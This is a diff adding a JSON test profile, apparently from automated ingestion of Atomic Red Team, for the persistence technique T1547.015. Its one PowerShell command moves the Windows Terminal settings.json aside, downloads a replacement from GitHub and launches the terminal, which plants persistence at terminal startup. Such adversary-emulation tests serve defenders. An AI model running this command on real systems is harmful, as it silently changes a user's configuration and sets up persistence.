@@ -1,0 +1,23 @@
+{
+  "profile_id": "profile_t1547_015",
+  "name": "T1547.015: Boot or Logon Autostart Execution: Login Items",
+  "tactical_phase": "Persistence",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1547.015.",
+  "technique_ids": [
+    "T1547.015"
+  ],
+  "chain_sequence": [
+    1
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1547.015",
+      "technique_name": "Boot or Logon Autostart Execution: Login Items",
+      "name": "Persistence by modifying Windows Terminal profile",
+      "auto_generated_guid": "ec5d76ef-82fe-48da-b931-bdb25a62bc65",
+      "executor": "powershell",
+      "command": "mv #{settings_json_def} #{settings_json_tmp}\nInvoke-WebRequest \"https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.015/src/settings.json?raw=true\" -OutFile \"#{settings_json_def}\"\nwt.exe\n"
+    }
+  ]
+}
